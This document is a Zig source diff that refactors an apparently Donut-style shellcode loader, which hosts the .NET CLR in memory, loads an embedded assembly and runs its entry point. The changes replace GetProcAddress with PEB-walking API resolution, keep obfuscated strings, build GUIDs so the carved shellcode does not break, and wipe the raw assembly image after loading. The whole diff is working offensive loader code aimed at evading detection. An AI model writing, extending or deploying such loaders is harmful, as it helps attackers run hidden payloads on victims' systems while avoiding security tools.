@@ -62,7 +62,6 @@ const CP_ACP: u32 = 0;
 // ---------------------------------------------------------------------------
 
 const Api = struct {
-    GetProcAddress: ?*const fn (hModule: *anyopaque, lpProcName: [*:0]const u8) callconv(windows.WINAPI) usize = null,
     LoadLibraryA: ?*const fn (lpLibFileName: [*:0]const u8) callconv(windows.WINAPI) ?*anyopaque = null,
     VirtualAlloc: ?*const fn (lpAddress: usize, dwSize: usize, flAllocationType: u32, flProtect: u32) callconv(windows.WINAPI) [*c]u8 = null,
     VirtualFree: ?*const fn (lpAddress: [*c]u8, dwSize: usize, dwFreeType: u32) callconv(windows.WINAPI) u32 = null,
@@ -75,11 +74,9 @@ const Api = struct {
 // ---------------------------------------------------------------------------
 
 const OleApi = struct {
-    SafeArrayCreate: ?*const fn (vt: u16, cDims: u32, rgsabound: *const abi.SAFEARRAYBOUND) callconv(windows.WINAPI) ?*abi.SAFEARRAY = null,
     SafeArrayCreateVector: ?*const fn (vt: u16, lLbound: i32, cElements: u32) callconv(windows.WINAPI) ?*abi.SAFEARRAY = null,
     SafeArrayPutElement: ?*const fn (psa: *abi.SAFEARRAY, rgIndices: *i32, pv: ?*const anyopaque) callconv(windows.WINAPI) abi.HRESULT = null,
     SafeArrayDestroy: ?*const fn (psa: *abi.SAFEARRAY) callconv(windows.WINAPI) abi.HRESULT = null,
-    SafeArrayGetLBound: ?*const fn (psa: *abi.SAFEARRAY, nDim: u32, plLbound: *i32) callconv(windows.WINAPI) abi.HRESULT = null,
     SafeArrayGetUBound: ?*const fn (psa: *abi.SAFEARRAY, nDim: u32, plUbound: *i32) callconv(windows.WINAPI) abi.HRESULT = null,
     SysAllocString: ?*const fn (psz: [*:0]const u16) callconv(windows.WINAPI) abi.BSTR = null,
     SysFreeString: ?*const fn (bstrString: abi.BSTR) callconv(windows.WINAPI) void = null,
@@ -99,37 +96,22 @@ inline fn loadDll(api: *const Api, comptime name: []const u8) ?*anyopaque {
     return api.LoadLibraryA.?(n);
 }
 
-inline fn loadProc(api: *const Api, h: ?*anyopaque, comptime name: []const u8) usize {
-    const m = h orelse return 0;
-    const n = obf.z(name);
-    return api.GetProcAddress.?(m, n);
-}
+inline fn loadSecondary(api: *const Api, ole: *OleApi, ms: *Mscoree, sh: *ShellApi) bool {
+    const h_ole = loadDll(api, "oleaut32.dll") orelse return false;
+    const h_ms = loadDll(api, "mscoree.dll") orelse return false;
+    const h_sh = loadDll(api, "shell32.dll") orelse return false;
 
-inline fn loadOle(api: *const Api, ole: *OleApi) bool {
-    const h = loadDll(api, "oleaut32.dll") orelse return false;
-    inline for (@typeInfo(OleApi).Struct.fields) |field| {
-        const p = loadProc(api, h, field.name);
-        if (p == 0) return false;
-        @field(ole, field.name) = @ptrFromInt(p);
-    }
-    return true;
-}
+    var ole_buf: peb.SlotBuf = undefined;
+    var ms_buf: peb.SlotBuf = undefined;
+    var sh_buf: peb.SlotBuf = undefined;
+    const targets = [3]peb.Target{
+        peb.makeTarget(OleApi, ole, h_ole, &ole_buf),
+        peb.makeTarget(Mscoree, ms, h_ms, &ms_buf),
+        peb.makeTarget(ShellApi, sh, h_sh, &sh_buf),
+    };
+    peb.scanTargets(&targets);
 
-inline fn loadMscoree(api: *const Api, ms: *Mscoree) bool {
-    const h = loadDll(api, "mscoree.dll") orelse return false;
-    const p1 = loadProc(api, h, "CLRCreateInstance");
-    if (p1 != 0) ms.CLRCreateInstance = @ptrFromInt(p1);
-    const p2 = loadProc(api, h, "CorBindToRuntime");
-    if (p2 != 0) ms.CorBindToRuntime = @ptrFromInt(p2);
-    return ms.CLRCreateInstance != null or ms.CorBindToRuntime != null;
-}
-
-inline fn loadShell(api: *const Api, sh: *ShellApi) bool {
-    const h = loadDll(api, "shell32.dll") orelse return false;
-    const p = loadProc(api, h, "CommandLineToArgvW");
-    if (p == 0) return false;
-    sh.CommandLineToArgvW = @ptrFromInt(p);
-    return true;
+    return peb.allPresent(OleApi, ole) and peb.anyPresent(Mscoree, ms) and peb.allPresent(ShellApi, sh);
 }
 
 // ---------------------------------------------------------------------------
@@ -139,11 +121,12 @@ inline fn loadShell(api: *const Api, sh: *ShellApi) bool {
 /// Fill an `abi.GUID` with volatile stores. Returning a GUID by value lets LLVM put
 /// 8-byte chunks into .rdata on x86, which breaks the carved shellcode.
 inline fn makeGuid(dst: *abi.GUID, comptime d1: u32, comptime d2: u16, comptime d3: u16, comptime d4: [8]u8) void {
-    const vp: *volatile abi.GUID = dst;
-    vp.Data1 = d1;
-    vp.Data2 = d2;
-    vp.Data3 = d3;
-    inline for (0..8) |i| vp.Data4[i] = d4[i];
+    const lo: u64 = d1 | (@as(u64, d2) << 32) | (@as(u64, d3) << 48);
+    var hi: u64 = 0;
+    inline for (d4, 0..) |b, i| hi |= @as(u64, b) << (8 * i);
+    const vp: *align(1) volatile [2]u64 = @ptrCast(dst);
+    vp[0] = lo;
+    vp[1] = hi;
 }
 
 inline fn clsidMetaHost(dst: *abi.GUID) void {
@@ -210,23 +193,12 @@ inline fn emptyVariant() abi.VARIANT {
 }
 
 inline fn toWide(api: *const Api, src: []const u8, dst: [*]u16, cap: i32) void {
-    if (src.len == 0) {
-        dst[0] = 0;
-        return;
-    }
     var n = api.MultiByteToWideChar.?(CP_UTF8, 0, @ptrCast(src.ptr), @intCast(src.len), dst, cap);
     if (n <= 0) {
         // Windows argv/ANSI input is not necessarily UTF-8.
         n = api.MultiByteToWideChar.?(CP_ACP, 0, @ptrCast(src.ptr), @intCast(src.len), dst, cap);
     }
-    if (n > 0) {
-        dst[@intCast(n)] = 0;
-        return;
-    }
-    var i: usize = 0;
-    const lim: usize = @intCast(cap - 1);
-    while (i < src.len and i < lim) : (i += 1) dst[i] = src[i];
-    dst[i] = 0;
+    dst[if (n > 0) @intCast(n) else 0] = 0;
 }
 
 // ---------------------------------------------------------------------------
@@ -261,12 +233,12 @@ const AssemblyCtx = struct {
 };
 
 /// Try one runtime version. Returns ICorRuntimeHost on success.
-inline fn tryRuntime(icmh: ?*anyopaque, ver: abi.Wide, out_icri: *?*anyopaque) ?*anyopaque {
+inline fn tryRuntime(icmh: ?*anyopaque, ver: abi.Wide, out_icri: *?*anyopaque, clsid: *const abi.GUID, iid: *const abi.GUID) ?*anyopaque {
     out_icri.* = null;
-    var iid: abi.GUID = undefined;
-    iidRuntimeInfo(&iid);
+    var iid_runtime: abi.GUID = undefined;
+    iidRuntimeInfo(&iid_runtime);
     var icri: ?*anyopaque = null;
-    var hr = fnAt(FnGetRuntime, icmh, abi.slot_metahost_getruntime)(icmh.?, ver, &iid, &icri);
+    var hr = fnAt(FnGetRuntime, icmh, abi.slot_metahost_getruntime)(icmh.?, ver, &iid_runtime, &icri);
     if (!succeeded(hr) or icri == null) return null;
 
     var loadable: i32 = 0;
@@ -276,12 +248,8 @@ inline fn tryRuntime(icmh: ?*anyopaque, ver: abi.Wide, out_icri: *?*anyopaque) ?
         return null;
     }
 
-    var clsid: abi.GUID = undefined;
-    clsidCorRuntimeHost(&clsid);
-    var iidh: abi.GUID = undefined;
-    iidCorRuntimeHost(&iidh);
     var icrh: ?*anyopaque = null;
-    hr = fnAt(FnGetInterface, icri, abi.slot_runtimeinfo_getinterface)(icri.?, &clsid, &iidh, &icrh);
+    hr = fnAt(FnGetInterface, icri, abi.slot_runtimeinfo_getinterface)(icri.?, clsid, iid, &icrh);
     if (!succeeded(hr) or icrh == null) {
         release(icrh);
         release(icri);
@@ -291,21 +259,18 @@ inline fn tryRuntime(icmh: ?*anyopaque, ver: abi.Wide, out_icri: *?*anyopaque) ?
     return icrh;
 }
 
-inline fn runtimeAscii(icmh: ?*anyopaque, comptime ver: []const u8, out_icri: *?*anyopaque) ?*anyopaque {
-    var w: [ver.len + 1]u16 = undefined;
-    return tryRuntime(icmh, obf.wideInto(ver, &w), out_icri);
-}
-
 inline fn loadAssembly(
-    api: *const Api,
     ole: *const OleApi,
+    ms: *const Mscoree,
     ctx: *AssemblyCtx,
     assembly: []u8,
     runtime: abi.Wide,
     domain: abi.Wide,
 ) bool {
-    var ms: Mscoree = .{};
-    if (!loadMscoree(api, &ms)) return false;
+    var clsid_cor: abi.GUID = undefined;
+    clsidCorRuntimeHost(&clsid_cor);
+    var iid_cor: abi.GUID = undefined;
+    iidCorRuntimeHost(&iid_cor);
 
     if (ms.CLRCreateInstance) |clrCreate| {
         var clsid: abi.GUID = undefined;
@@ -317,15 +282,17 @@ inline fn loadAssembly(
         if (succeeded(hr) and ctx.icmh != null) {
             // v4 -> v2 -> metadata / -r, following donut_ollvm 73777cf.
             // Keep this order in sync with dotnetblob.runtimeCandidates().
-            if (runtimeAscii(ctx.icmh, "v4.0.30319", &ctx.icri)) |h| {
-                ctx.icrh = h;
-                dbg("runtime v4 ok icrh={*}", .{h});
-            } else if (runtimeAscii(ctx.icmh, "v2.0.50727", &ctx.icri)) |h| {
-                ctx.icrh = h;
-                dbg("runtime v2 ok icrh={*}", .{h});
-            } else if (runtime[0] != 0) {
-                ctx.icrh = tryRuntime(ctx.icmh, runtime, &ctx.icri);
-                dbg("runtime blob ok icrh={*}", .{ctx.icrh});
+            var w4: [11]u16 = undefined;
+            var w2: [11]u16 = undefined;
+            const versions = [3]abi.Wide{
+                obf.wideInto("v4.0.30319", &w4),
+                obf.wideInto("v2.0.50727", &w2),
+                runtime,
+            };
+            for (versions) |ver| {
+                if (ver[0] == 0) continue;
+                ctx.icrh = tryRuntime(ctx.icmh, ver, &ctx.icri, &clsid_cor, &iid_cor);
+                if (ctx.icrh != null) break;
             }
 
             if (ctx.icrh == null) {
@@ -342,11 +309,7 @@ inline fn loadAssembly(
     // CLRCreateInstance missing or all runtime candidates failed
     if (ctx.icrh == null) {
         if (ms.CorBindToRuntime) |bind| {
-            var clsid: abi.GUID = undefined;
-            clsidCorRuntimeHost(&clsid);
-            var iid: abi.GUID = undefined;
-            iidCorRuntimeHost(&iid);
-            const hr = bind(null, null, &clsid, &iid, &ctx.icrh);
+            const hr = bind(null, null, &clsid_cor, &iid_cor, &ctx.icrh);
             dbg("CorBindToRuntime hr={x} icrh={*}", .{ hr, ctx.icrh });
             if (!succeeded(hr) or ctx.icrh == null) return false;
         } else return false;
@@ -371,11 +334,7 @@ inline fn loadAssembly(
     dbg("QI AppDomain hr={x} ad={*}", .{ hr, ctx.ad });
     if (!succeeded(hr) or ctx.ad == null) return false;
 
-    var sab = abi.SAFEARRAYBOUND{
-        .cElements = @intCast(assembly.len),
-        .lLbound = 0,
-    };
-    const sa = ole.SafeArrayCreate.?(VT_UI1, 1, &sab) orelse return false;
+    const sa = ole.SafeArrayCreateVector.?(VT_UI1, 0, @intCast(assembly.len)) orelse return false;
     const dst: [*]u8 = @ptrCast(@alignCast(sa.pvData orelse {
         _ = ole.SafeArrayDestroy.?(sa);
         return false;
@@ -388,20 +347,20 @@ inline fn loadAssembly(
 
     // erase the raw image, just like donut
     i = 0;
-    while (i < assembly.len) : (i += 1) dst[i] = 0;
-    i = 0;
-    while (i < assembly.len) : (i += 1) assembly[i] = 0;
+    while (i < assembly.len) : (i += 1) {
+        dst[i] = 0;
+        assembly[i] = 0;
+    }
 
     _ = ole.SafeArrayDestroy.?(sa);
     return succeeded(hr) and ctx.as != null;
 }
 
-inline fn invoke3(mi: ?*anyopaque, args_sa: ?*abi.SAFEARRAY) abi.HRESULT {
+inline fn invoke3(mi: ?*anyopaque, args_sa: ?*abi.SAFEARRAY) void {
     const empty = emptyVariant();
-    var ret = emptyVariant();
+    var ret: abi.VARIANT = undefined;
     const hr = fnAt(FnInvoke3, mi, abi.slot_methodinfo_invoke3)(mi.?, empty, args_sa, &ret);
     dbg("Invoke_3 hr={x}", .{hr});
-    return hr;
 }
 
 inline fn invokeEntryPoint(api: *const Api, ole: *const OleApi, sh: *const ShellApi, ctx: *AssemblyCtx, args: abi.Wide) bool {
@@ -413,17 +372,15 @@ inline fn invokeEntryPoint(api: *const Api, ole: *const OleApi, sh: *const Shell
     var pinfo: ?*abi.SAFEARRAY = null;
     hr = fnAt(FnGetParameters, ctx.mi, abi.slot_methodinfo_getparameters)(ctx.mi.?, &pinfo);
     if (succeeded(hr) and pinfo != null) {
-        var lo: i32 = 0;
         var hi: i32 = 0;
-        const h1 = ole.SafeArrayGetLBound.?(pinfo.?, 1, &lo);
         const h2 = ole.SafeArrayGetUBound.?(pinfo.?, 1, &hi);
-        if (succeeded(h1) and succeeded(h2)) has_params = (hi - lo + 1) > 0;
-        dbg("GetParameters hr={x} lb={d} ub={d} has={}", .{ hr, lo, hi, has_params });
+        if (succeeded(h2)) has_params = hi >= 0;
+        dbg("GetParameters hr={x} ub={d} has={}", .{ hr, hi, has_params });
         _ = ole.SafeArrayDestroy.?(pinfo.?);
     }
 
     if (!has_params) {
-        _ = invoke3(ctx.mi, null);
+        invoke3(ctx.mi, null);
         return true;
     }
 
@@ -451,26 +408,20 @@ inline fn invokeEntryPoint(api: *const Api, ole: *const OleApi, sh: *const Shell
     }
 
     dbg("args argc={d} argv={*} str_sa={*}", .{ argc, argv, str_sa });
-    const var_sa = ole.SafeArrayCreateVector.?(VT_VARIANT, 0, 1);
-    if (var_sa) |asa| {
-        if (str_sa) |ssa| {
-            var v = emptyVariant();
+    var call_sa: ?*abi.SAFEARRAY = null;
+    if (str_sa) |ssa| {
+        if (ole.SafeArrayCreateVector.?(VT_VARIANT, 0, 1)) |asa| {
+            var v: abi.VARIANT = undefined;
             v.vt = VT_ARRAY | VT_BSTR;
             v.data.parray = ssa;
             var idx: i32 = 0;
-            const hput = ole.SafeArrayPutElement.?(asa, &idx, @ptrCast(&v));
-            dbg("PutElement variant hr={x}", .{hput});
-            _ = invoke3(ctx.mi, asa);
-            _ = ole.SafeArrayDestroy.?(asa);
-            _ = ole.SafeArrayDestroy.?(ssa);
-        } else {
-            _ = ole.SafeArrayDestroy.?(asa);
-            _ = invoke3(ctx.mi, null);
+            _ = ole.SafeArrayPutElement.?(asa, &idx, @ptrCast(&v));
+            call_sa = asa;
         }
-    } else {
-        if (str_sa) |ssa| _ = ole.SafeArrayDestroy.?(ssa);
-        _ = invoke3(ctx.mi, null);
     }
+    invoke3(ctx.mi, call_sa);
+    if (call_sa) |asa| _ = ole.SafeArrayDestroy.?(asa);
+    if (str_sa) |ssa| _ = ole.SafeArrayDestroy.?(ssa);
     return true;
 }
 
@@ -488,21 +439,15 @@ inline fn invokeMethod(ole: *const OleApi, sh: *const ShellApi, ctx: *AssemblyCt
         var argc: i32 = 0;
         const argv = sh.CommandLineToArgvW.?(args, &argc);
         if (argv != null and argc > 0) {
-            args_sa = ole.SafeArrayCreateVector.?(VT_VARIANT, 0, @intCast(argc));
-            if (args_sa) |asa| {
+            if (ole.SafeArrayCreateVector.?(VT_VARIANT, 0, @intCast(argc))) |asa| {
                 var i: i32 = 0;
                 while (i < argc) : (i += 1) {
-                    var v = emptyVariant();
+                    var v: abi.VARIANT = undefined;
                     v.vt = VT_BSTR;
                     v.data.bstrVal = ole.SysAllocString.?(argv.?[@intCast(i)].?);
-                    const h = ole.SafeArrayPutElement.?(asa, &i, @ptrCast(&v));
-                    if (!succeeded(h)) {
-                        ole.SysFreeString.?(v.data.bstrVal);
-                        _ = ole.SafeArrayDestroy.?(asa);
-                        args_sa = null;
-                        break;
-                    }
+                    _ = ole.SafeArrayPutElement.?(asa, &i, @ptrCast(&v));
                 }
+                args_sa = asa;
             }
         }
     }
@@ -510,7 +455,7 @@ inline fn invokeMethod(ole: *const OleApi, sh: *const ShellApi, ctx: *AssemblyCt
     // BindingFlags_InvokeMethod | BindingFlags_Static | BindingFlags_Public
     const flags: i32 = 0x100 | 0x8 | 0x10;
     const empty = emptyVariant();
-    var ret = emptyVariant();
+    var ret: abi.VARIANT = undefined;
     hr = fnAt(FnInvokeMember3, ctx.type_, abi.slot_type_invokemember3)(
         ctx.type_.?,
         method_bstr,
@@ -551,7 +496,6 @@ inline fn freeAssembly(ctx: *AssemblyCtx) void {
     release(ctx.iu);
     release(ctx.icri);
     release(ctx.icmh);
-    ctx.* = .{};
 }
 
 inline fn runAssembly(api: *const Api, ole: *const OleApi, sh: *const ShellApi, ctx: *AssemblyCtx, typ: u32, cls: abi.Wide, method: abi.Wide, args: abi.Wide) bool {
@@ -574,16 +518,11 @@ inline fn runBlob(api: *const Api, blob: []u8) u32 {
     // The loader erases the raw assembly image after Load_3.
     const assembly = @constCast(parsed.assembly);
 
-    var w_runtime: [dotnetblob.max_name + 1]u16 = undefined;
-    var w_domain: [dotnetblob.max_name + 1]u16 = undefined;
-    var w_cls: [dotnetblob.max_name + 1]u16 = undefined;
-    var w_method: [dotnetblob.max_name + 1]u16 = undefined;
+    var wide: [4][dotnetblob.max_name + 1]u16 = undefined;
+    for ([4][]const u8{ runtime, domain, cls, method }, 0..) |src, i| {
+        toWide(api, src, &wide[i], dotnetblob.max_name);
+    }
     var w_empty: [1]u16 = .{0};
-
-    toWide(api, runtime, &w_runtime, dotnetblob.max_name);
-    toWide(api, domain, &w_domain, dotnetblob.max_name);
-    toWide(api, cls, &w_cls, dotnetblob.max_name);
-    toWide(api, method, &w_method, dotnetblob.max_name);
 
     var args_buf: ?[*]u16 = null;
     var w_args: abi.Wide = @ptrCast(&w_empty);
@@ -598,15 +537,16 @@ inline fn runBlob(api: *const Api, blob: []u8) u32 {
 
     var rc: u32 = 0;
     var ole: OleApi = .{};
+    var ms: Mscoree = .{};
     var sh: ShellApi = .{};
-    if (!loadOle(api, &ole) or !loadShell(api, &sh)) {
+    if (!loadSecondary(api, &ole, &ms, &sh)) {
         rc = 5;
     } else {
         var ctx: AssemblyCtx = .{};
-        if (!loadAssembly(api, &ole, &ctx, assembly, @ptrCast(&w_runtime), @ptrCast(&w_domain))) {
+        if (!loadAssembly(&ole, &ms, &ctx, assembly, @ptrCast(&wide[0]), @ptrCast(&wide[1]))) {
             freeAssembly(&ctx);
             rc = 6;
-        } else if (!runAssembly(api, &ole, &sh, &ctx, typ, @ptrCast(&w_cls), @ptrCast(&w_method), w_args)) {
+        } else if (!runAssembly(api, &ole, &sh, &ctx, typ, @ptrCast(&wide[2]), @ptrCast(&wide[3]), w_args)) {
             freeAssembly(&ctx);
             rc = 7;
         } else {
